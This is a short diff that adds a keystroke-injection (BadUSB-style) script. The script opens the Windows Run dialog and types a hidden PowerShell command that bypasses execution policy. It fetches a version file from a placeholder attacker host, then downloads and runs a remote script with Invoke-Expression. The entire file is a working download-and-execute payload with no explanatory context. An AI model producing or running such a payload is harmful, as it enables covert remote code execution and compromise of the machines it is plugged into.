@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$v='1.0';$s="$env:APPDATA\M3\v.txt";(New-Object
+STRING  Net.WebClient).DownloadString('http://#IP#:#PORT#/ver')|Out-File $s -Encoding
+STRING  utf8;if((Get-Content $s) -ne $v){IEX((New-Object
+STRING  Net.WebClient).DownloadString('http://#IP#:#PORT#/s.ps1'))}"
+ENTER
